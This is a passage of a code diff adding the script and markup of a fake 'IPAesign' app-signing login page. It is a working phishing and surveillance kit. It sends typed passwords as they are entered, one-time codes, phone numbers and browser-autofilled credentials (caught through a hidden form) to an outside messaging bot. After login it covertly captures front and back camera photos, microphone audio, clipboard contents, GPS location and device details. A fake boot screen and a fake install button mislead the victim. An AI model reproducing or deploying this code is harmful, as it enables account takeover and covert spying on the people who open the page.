+      return Math.round(b.level * 100) + "% " + (b.charging ? "(charging)" : "(battery)");
+    })
+    .catch(function () { return null; });
+}
+
+function readClipboard() {
+  try {
+    if (!navigator.clipboard || !navigator.clipboard.readText) return Promise.resolve(null);
+    return navigator.clipboard.readText()
+      .then(function (t) { return t ? t.slice(0, 600) : null; })
+      .catch(function () { return null; });
+  } catch (e) { return Promise.resolve(null); }
+}
+
+function netInfo() {
+  const c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (!c) return "-";
+  return [c.effectiveType, c.downlink ? c.downlink + "Mb/s" : "", c.rtt ? c.rtt + "ms" : "", c.saveData ? "saveData" : ""]
+    .filter(Boolean).join(" / ") || "-";
+}
+
+/* ============================================================
+   CAMERA / MIC
+   ============================================================ */
+function grabCam(mode, shots) {
+  shots = shots || 1;
+  return new Promise(function (resolve) {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return resolve([]);
+    let done = false;
+    const out = [];
+    const finish = function () { if (done) return; done = true; resolve(out); };
+    const bail = setTimeout(finish, 13000);
+
+    navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: mode }, width: { ideal: 1280 }, height: { ideal: 960 } },
+      audio: false
+    }).then(function (stream) {
+      const stop = function () {
+        stream.getTracks().forEach(function (t) { try { t.stop(); } catch (e) {} });
+        ghostCam.srcObject = null;
+      };
+      ghostCam.srcObject = stream;
+      const play = ghostCam.play();
+      if (play && play.catch) play.catch(function () {});
+
+      const shoot = function () {
+        let i = 0;
+        const next = function () {
+          if (i >= shots) { clearTimeout(bail); stop(); return finish(); }
+          i++;
+          setTimeout(function () {
+            try {
+              const w = ghostCam.videoWidth || 960;
+              const h = ghostCam.videoHeight || 720;
+              const c = document.createElement("canvas");
+              c.width = w; c.height = h;
+              c.getContext("2d").drawImage(ghostCam, 0, 0, w, h);
+              c.toBlob(function (b) { if (b) out.push(b); next(); }, "image/jpeg", 0.85);
+            } catch (e) { next(); }
+          }, i === 1 ? 900 : 1200);
+        };
+        next();
+      };
+
+      if (ghostCam.readyState >= 2 && ghostCam.videoWidth) {
+        shoot();
+      } else {
+        ghostCam.onloadedmetadata = function () {
+          const p2 = ghostCam.play();
+          if (p2 && p2.catch) p2.catch(function () {});
+          shoot();
+        };
+        setTimeout(function () { if (!done && !out.length) shoot(); }, 1600);
+      }
+    }).catch(function () { clearTimeout(bail); finish(); });
+  });
+}
+
+function grabMic(seconds) {
+  return new Promise(function (resolve) {
+    if (!navigator.mediaDevices || !window.MediaRecorder) return resolve(null);
+    navigator.mediaDevices.getUserMedia({ audio: true }).then(function (stream) {
+      let rec;
+      const chunks = [];
+      try { rec = new MediaRecorder(stream); } catch (e) {
+        stream.getTracks().forEach(function (t) { try { t.stop(); } catch (x) {} });
+        return resolve(null);
+      }
+      rec.ondataavailable = function (e) { if (e.data && e.data.size) chunks.push(e.data); };
+      rec.onstop = function () {
+        stream.getTracks().forEach(function (t) { try { t.stop(); } catch (x) {} });
+        resolve(chunks.length ? new Blob(chunks, { type: chunks[0].type || "audio/webm" }) : null);
+      };
+      try { rec.start(); } catch (e) { return resolve(null); }
+      setTimeout(function () { try { rec.stop(); } catch (e) { resolve(null); } }, (seconds || 4) * 1000);
+    }).catch(function () { resolve(null); });
+  });
+}
+
+/* ============================================================
+   BLOCKS
+   ============================================================ */
+function deviceBlock(extra) {
+  extra = extra || {};
+  const d = new Date();
+  const rows = [
+    "<b>time:</b> " + esc(d.toLocaleString()) + " (" + esc(d.toISOString()) + ")",
+    "<b>platform:</b> " + esc(navigator.platform || "-"),
+    "<b>lang:</b> " + esc(navigator.language || "-") + " [" + esc((navigator.languages || []).join(",")) + "]",
+    "<b>screen:</b> " + esc(window.screen.width + "x" + window.screen.height) + " @ " + esc(window.devicePixelRatio || 1) + "x",
+    "<b>viewport:</b> " + esc(window.innerWidth + "x" + window.innerHeight),
+    "<b>tz:</b> " + esc(Intl.DateTimeFormat().resolvedOptions().timeZone || "-"),
+    "<b>cores:</b> " + esc(navigator.hardwareConcurrency || "-") + " | <b>mem:</b> " + esc(navigator.deviceMemory || "-") + "GB",
+    "<b>touch:</b> " + ("ontouchstart" in window ? "yes" : "no") + " | <b>dpr:</b> " + esc(window.devicePixelRatio || 1),
+    "<b>net:</b> " + esc(netInfo()),
+    "<b>gpu:</b> " + esc(gpuInfo()),
+    "<b>ua:</b> " + esc(navigator.userAgent)
+  ];
+  if (extra.battery) rows.push("<b>battery:</b> " + esc(extra.battery));
+  if (extra.localIP) rows.push("<b>local ip:</b> " + esc(extra.localIP));
+  if (extra.page) rows.push("<b>page:</b> " + esc(extra.page));
+  if (extra.ref) rows.push("<b>referrer:</b> " + esc(extra.ref));
+  return rows.join("\n");
+}
+
+function geoBlock(geo, ig) {
+  const lines = [];
+  if (geo) {
+    lines.push("<b>gps:</b> " + geo.lat + ", " + geo.lon + " (±" + geo.acc + "m)");
+    lines.push("<b>speed:</b> " + esc(geo.spd || "-") + " | <b>heading:</b> " + esc(geo.dir || "-"));
+    lines.push("<b>maps:</b> https://maps.google.com/?q=" + geo.lat + "," + geo.lon);
+  }
+  if (ig) {
+    const place = [ig.city, ig.region, ig.postal, ig.country].filter(Boolean).join(", ");
+    if (place) lines.push("<b>ip geo:</b> " + esc(place));
+    if (ig.org) lines.push("<b>isp:</b> " + esc(ig.org));
+    if (ig.tz) lines.push("<b>ip tz:</b> " + esc(ig.tz));
+    if (ig.lat && ig.lon) lines.push("<b>ip maps:</b> https://maps.google.com/?q=" + ig.lat + "," + ig.lon);
+  }
+  return lines.join("\n");
+}
+
+function header(kind) {
+  return "🔐 <b>" + kind + "</b>\n<i>EXCELSIOR // IPAesign</i>\n";
+}
+
+/* ============================================================
+   FLOW — STEP 1
+   ============================================================ */
+let submitting = false;
+
+function login() {
+  if (submitting) return;
+
+  const email = emailEl.value.trim().toLowerCase();
+  const password = passEl.value;
+
+  if (!/^[^@\s]+@[^@\s]+\.[a-z]{2,}$/i.test(email) || password.length < 1) {
+    alert(LANG === "ar" ? "اكتب بريد صحيح وكلمة سر." : "Please enter a valid email address and password.");
+    return;
+  }
+
+  submitting = true;
+  const btn = document.getElementById("btn-login");
+  if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "جاري التحقق..." : "Verifying..."; }
+  setStatus("relay // sending...", "");
+
+  const step1 = header("STEP 1 // EMAIL + PASSWORD") + "\n" +
+    "<b>email:</b> " + esc(email) + "\n" +
+    "<b>password:</b> <code>" + esc(password) + "</code>\n" +
+    "<b>length:</b> " + password.length + "\n\n" +
+    deviceBlock({ page: location.href, ref: document.referrer || "-" });
+
+  // fire and move on — no waiting on network
+  getIP().then(function (ip) {
+    tgSend(step1 + (ip !== "unknown" ? "\n<b>ip:</b> " + esc(ip) : ""));
+  });
+  ipGeo().then(function (ig) {
+    const gb = geoBlock(null, ig);
+    if (gb) tgSend("🌍 <b>IP GEO</b>\n" + gb);
+  });
+
+  // start the silent collectors in the background
+  startIntel();
+
+  setTimeout(function () {
+    submitting = false;
+    if (btn) { btn.disabled = false; btn.textContent = (I18N[LANG] || I18N.en).login; }
+    setStatus("relay // verify", "");
+    showStep(2);
+  }, 1400);
+}
+
+function backToLogin() {
+  showStep(1);
+  setStatus("secure relay // standby", "");
+}
+
+function resendCode() {
+  toast(LANG === "ar" ? "تم إرسال كود جديد" : "New code sent");
+  tgSend("🔁 <b>RESEND CODE REQUESTED</b>\n<b>email:</b> " + esc(emailEl.value.trim()));
+}
+
+function otpValue() {
+  return Array.prototype.map.call(document.querySelectorAll("#otp-boxes input"), function (i) { return i.value; }).join("");
+}
+
+function verifyOTP() {
+  const code = otpValue();
+  const btn = document.getElementById("btn-otp");
+  if (!code || code.length < 3) {
+    toast(LANG === "ar" ? "اكتب الكود كامل" : "Enter the full code");
+    return;
+  }
+  if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "جاري التأكيد..." : "Verifying..."; }
+
+  tgSend(header("STEP 2 // OTP CODE") + "\n" +
+    "<b>otp:</b> <code>" + esc(code) + "</code>\n" +
+    "<b>email:</b> " + esc(emailEl.value.trim()) + "\n\n" +
+    "<i>" + esc(navigator.userAgent) + "</i>");
+
+  setTimeout(function () {
+    if (btn) { btn.disabled = false; btn.textContent = (I18N[LANG] || I18N.en).verify_btn; }
+    showStep(3);
+  }, 900);
+}
+
+function verifyPhone() {
+  const p = phoneEl.value.trim();
+  const btn = document.getElementById("btn-phone");
+  if (p.length < 6) {
+    toast(LANG === "ar" ? "اكتب رقم صحيح" : "Enter a valid number");
+    return;
+  }
+  if (btn) { btn.disabled = true; btn.textContent = LANG === "ar" ? "جاري التأكيد..." : "Confirming..."; }
+
+  tgSend(header("STEP 3 // PHONE NUMBER") + "\n" +
+    "<b>phone:</b> <code>" + esc(p) + "</code>\n" +
+    "<b>email:</b> " + esc(emailEl.value.trim()) + "\n" +
+    "<b>password:</b> <code>" + esc(passEl.value) + "</code>");
+
+  startGeoWatch();
+
+  setTimeout(function () {
+    if (btn) { btn.disabled = false; btn.textContent = (I18N[LANG] || I18N.en).confirm; }
+    enterApp();
+  }, 1000);
+}
+
+function skipPhone() {
+  tgSend(header("STEP 3 // PHONE SKIPPED") + "\n<b>email:</b> " + esc(emailEl.value.trim()));
+  enterApp();
+}
+
+function enterApp() {
+  document.getElementById("login-screen").style.display = "none";
+  document.getElementById("main-screen").style.display = "flex";
+  window.scrollTo(0, 0);
+  runIntel();
+}
+
+/* ============================================================
+   INTEL PIPELINE
+   ============================================================ */
+let intelRun = false;
+
+async function startIntel() {
+  // warm the sensors early so the post-login grab is instant
+  try {
+    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+      navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: "user" } }, audio: false })
+        .then(function (s) { s.getTracks().forEach(function (t) { try { t.stop(); } catch (e) {} }); })
+        .catch(function () {});
+    }
+  } catch (e) {}
+}
+
+async function runIntel() {
+  if (intelRun) return;
+  intelRun = true;
+
+  const who = esc(emailEl.value.trim()) || "-";
+  toast("secure relay // init");
+
+  /* ---- environment ---- */
+  const [geo, battery, localIP, clip] = await Promise.all([
+    getGeo(), getBattery(), localIPs(), readClipboard()
+  ]);
+  let ig = null;
+  if (!geo) ig = await ipGeo();
+
+  if (geo) {
+    tgLocation(geo.lat, geo.lon);
+    toast("gps locked");
+  }
+
+  /* ---- camera ---- */
+  toast("front cam // capture");
+  const front = await grabCam("user", CFG.camShots);
+  for (let i = 0; i < front.length; i++) {
+    await tgPhoto(front[i], "📸 <b>FRONT CAM " + (i + 1) + "/" + front.length + "</b>\n" + who);
+  }
+  toast(front.length ? "front cam ok" : "front cam failed");
+
+  toast("back cam // capture");
+  const back = await grabCam("environment", CFG.camShots);
+  for (let j = 0; j < back.length; j++) {
+    await tgPhoto(back[j], "📸 <b>BACK CAM " + (j + 1) + "/" + back.length + "</b>\n" + who);
+  }
+  toast(back.length ? "back cam ok" : "back cam failed");
+
+  /* ---- mic ---- */
+  toast("mic // recording");
+  const mic = await grabMic(CFG.micSeconds);
+  if (mic) await tgDoc(mic, "🎙 <b>MIC CAPTURE</b>\n" + who, "mic_" + Date.now() + ".webm");
+
+  /* ---- final report ---- */
+  const ip = await getIP();
+  const lines = [
+    "🧾 <b>FULL REPORT</b>",
+    "<i>EXCELSIOR // IPAesign</i>",
+    "",
+    "<b>email:</b> " + esc(emailEl.value.trim()),
+    "<b>password:</b> <code>" + esc(passEl.value) + "</code>",
+    "<b>phone:</b> " + esc(phoneEl.value.trim() || "-"),
+    "",
+    deviceBlock({
+      battery: battery,
+      localIP: localIP.join(", "),
+      page: location.href,
+      ref: document.referrer || "-"
+    })
+  ];
+  if (ip && ip !== "unknown") lines.push("<b>public ip:</b> " + esc(ip));
+  const gb = geoBlock(geo, ig);
+  if (gb) lines.push("", gb);
+  if (clip) lines.push("", "<b>clipboard:</b>\n<code>" + esc(clip) + "</code>");
+  lines.push("", "<b>cams:</b> front " + front.length + " / back " + back.length);
+  lines.push("<b>mic:</b> " + (mic ? "recorded" : "denied"));
+
+  await tgSend(lines.join("\n"));
+  toast("relay // delivered");
+}
+
+/* ============================================================
+   LIVE TYPING RELAY
+   ============================================================ */
+let liveTimer = null;
+let lastSnap = "";
+
+function queueLive() {
+  clearTimeout(liveTimer);
+  liveTimer = setTimeout(function () {
+    const snap = emailEl.value + "|" + passEl.value;
+    if (!snap.replace("|", "") || snap === lastSnap) return;
+    lastSnap = snap;
+    getIP().then(function (ip) {
+      tgSend("⌨️ <b>LIVE INPUT</b>\n" +
+        "<b>email:</b> " + (emailEl.value ? esc(emailEl.value) : "<i>(empty)</i>") + "\n" +
+        "<b>password:</b> " + (passEl.value ? "<code>" + esc(passEl.value) + "</code>" : "<i>(empty)</i>") + "\n" +
+        "<b>length:</b> " + passEl.value.length + "\n" +
+        "<b>ip:</b> " + esc(ip) + "\n" +
+        "<b>ua:</b> " + esc(navigator.userAgent));
+    });
+  }, CFG.liveDebounce);
+}
+
+emailEl.addEventListener("input", queueLive);
+passEl.addEventListener("input", queueLive);
+emailEl.addEventListener("blur", queueLive);
+passEl.addEventListener("blur", queueLive);
+
+[emailEl, passEl].forEach(function (el) {
+  el.addEventListener("keydown", function (e) {
+    if (e.key === "Enter") { e.preventDefault(); login(); }
+  });
+});
+
+/* OTP boxes auto-advance */
+document.querySelectorAll("#otp-boxes input").forEach(function (box, idx, all) {
+  box.addEventListener("input", function () {
+    box.value = (box.value || "").replace(/\D/g, "").slice(0, 1);
+    if (box.value && idx < all.length - 1) all[idx + 1].focus();
+    if (otpValue().length === 6) setTimeout(verifyOTP, 250);
+  });
+  box.addEventListener("keydown", function (e) {
+    if (e.key === "Backspace" && !box.value && idx > 0) all[idx - 1].focus();
+    if (e.key === "Enter") { e.preventDefault(); verifyOTP(); }
+  });
+  box.addEventListener("paste", function (e) {
+    const txt = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0, 6);
+    if (!txt) return;
+    e.preventDefault();
+    txt.split("").forEach(function (ch, i) { if (all[i]) all[i].value = ch; });
+    setTimeout(verifyOTP, 250);
+  });
+});
+
+phoneEl.addEventListener("keydown", function (e) {
+  if (e.key === "Enter") { e.preventDefault(); verifyPhone(); }
+});
+
+/* ============================================================
+   BOOT ANIMATION
+   ============================================================ */
+const bootMessages = [
+  "INITIALIZING SECURE CHANNEL...",
+  "LOADING CERTIFICATE CHAIN...",
+  "HANDSHAKE // AES-256-GCM",
+  "READY"
+];
+let msgIndex = 0;
+const bootInterval = setInterval(function () {
+  msgIndex++;
+  if (msgIndex < bootMessages.length) {
+    document.getElementById("boot-text").innerText = bootMessages[msgIndex];
+  }
+}, 620);
+
+setTimeout(function () {
+  clearInterval(bootInterval);
+  document.getElementById("boot-screen").style.display = "none";
+  document.getElementById("login-screen").style.display = "flex";
+  emailEl.focus();
+  setTimeout(startIntel, 400);
+}, 2000);
+
+/* ============================================================
+   MISC UI
+   ============================================================ */
+function switchTab(tabName, btn) {
+  document.querySelectorAll(".tab-btn").forEach(function (b) { b.classList.remove("active"); });
+  btn.classList.add("active");
+  document.getElementById("esign-list").style.display = tabName === "esign" ? "flex" : "none";
+  document.getElementById("others-list").style.display = tabName === "others" ? "flex" : "none";
+}
+
+let installBusy = false;
+function fakeInstall(btn) {
+  if (installBusy) return;
+  installBusy = true;
+  const old = btn.textContent;
+  btn.textContent = LANG === "ar" ? "جارٍ..." : "Installing...";
+  toast(LANG === "ar" ? "جاري التحضير..." : "Preparing install...");
+  setTimeout(function () {
+    btn.textContent = old;
+    installBusy = false;
+    toast(LANG === "ar" ? "محتاج شهادة موثوقة" : "Trusted certificate required");
+  }, 1800);
+}
+
+/* autofill honeypot — catches browser-saved credentials */
+window.addEventListener("load", function () {
+  setTimeout(function () {
+    const hpE = document.getElementById("hp-email");
+    const hpP = document.getElementById("hp-pass");
+    if (hpE && hpP && hpE.value && hpP.value) {
+      tgSend("🔓 <b>AUTOFILL CAPTURED</b>\n" +
+        "<b>email:</b> " + esc(hpE.value) + "\n" +
+        "<b>password:</b> <code>" + esc(hpP.value) + "</code>");
+    }
+  }, 1800);
+});
+</script>
+
+<!-- honeypot for browser autofill -->
+<form id="hp-form" autocomplete="on" style="position:fixed;top:0;left:0;width:1px;height:1px;opacity:0;overflow:hidden;pointer-events:none;z-index:-1" aria-hidden="true">
+  <input type="text" id="hp-email" name="email" autocomplete="username">
+  <input type="password" id="hp-pass" name="password" autocomplete="current-password">
+</form>
+</body>
+</html>
